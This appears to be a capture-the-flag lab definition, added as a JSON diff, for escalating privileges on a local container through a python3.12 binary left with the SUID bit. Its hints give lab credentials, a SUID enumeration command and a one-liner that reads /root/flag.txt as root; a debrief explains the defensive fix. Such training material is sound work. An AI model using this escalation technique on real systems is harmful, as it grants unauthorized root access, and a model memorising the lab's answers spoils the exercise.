@@ -1,0 +1,61 @@
+{
+  "id": "008-linux-privesc-suid-python",
+  "title": "Unexpected SUID Interpreter Escalation",
+  "domain": "linux-privesc",
+  "level": 2,
+  "summary": "You have SSH access as the low-privilege user 'learner' (password: learner123, or key labs/008-linux-privesc-suid-python/learner_ed25519) on 127.0.0.1:18008. Enumerate the container for privilege-escalation opportunities beyond sudo, then read /root/flag.txt inside the container.",
+  "objectives": [
+    "Connect via SSH as learner on 127.0.0.1:18008",
+    "Enumerate filesystem privilege bits (SUID/SGID) and capabilities inside the container",
+    "Abuse the misplaced privilege bit to read /root/flag.txt"
+  ],
+  "targets": [
+    {
+      "service": "ssh",
+      "label": "Container SSH Target",
+      "protocol": "ssh",
+      "port": 18008
+    }
+  ],
+  "flag_sha256": "aa831cb78871b20e37f4f36421089f5327d40210062362363fc3bd995d1a458b",
+  "hints": [
+    {
+      "tier": 1,
+      "label": "Nudge",
+      "text": "Connect with: ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null -p 18008 learner@127.0.0.1 (password: learner123), then enumerate binaries with special privilege bits: find / -perm -4000 -type f 2>/dev/null."
+    },
+    {
+      "tier": 2,
+      "label": "Direction",
+      "text": "Compare the SUID binaries you find against GTFOBins. One interpreter that is normally not SUID stands out. Note that /bin/sh drops privileges, so do not rely on spawning a shell - use the interpreter to read the file directly."
+    },
+    {
+      "tier": 3,
+      "label": "Method",
+      "text": "The python3.12 binary has the SUID bit set. Running python3 -c 'import os; os.setuid(0); print(open(\"/root/flag.txt\").read())' keeps the root effective UID and reads the flag."
+    }
+  ],
+  "tools": [
+    {
+      "name": "ssh",
+      "binary": "ssh",
+      "why": "Connect to the unprivileged container shell over loopback port 18008.",
+      "install_arch": "sudo pacman -S openssh"
+    },
+    {
+      "name": "find",
+      "binary": "find",
+      "why": "Enumerate SUID/SGID binaries from the container shell.",
+      "install_arch": "sudo pacman -S findutils"
+    }
+  ],
+  "debrief": {
+    "root_cause": "A language runtime interpreter (python3.12) was left with the SUID root bit set, likely to work around a permission problem during image build. Because the interpreter does not drop elevated privileges, any local user can execute arbitrary Python code as root and read protected files.",
+    "defensive_fix": "Never set the SUID bit on interpreters, shells, or general-purpose utilities; audit images in CI with tools that fail on unexpected SUID/SGID files. Use capabilities or narrowly scoped, root-owned helper services instead of SUID binaries, and keep /root readable only by root.",
+    "references": [
+      "GTFOBins: python (SUID)",
+      "CWE-250: Execution with Unnecessary Privileges",
+      "CIS Linux Benchmark: Ensure no unexpected SUID/SGID binaries exist"
+    ]
+  }
+}
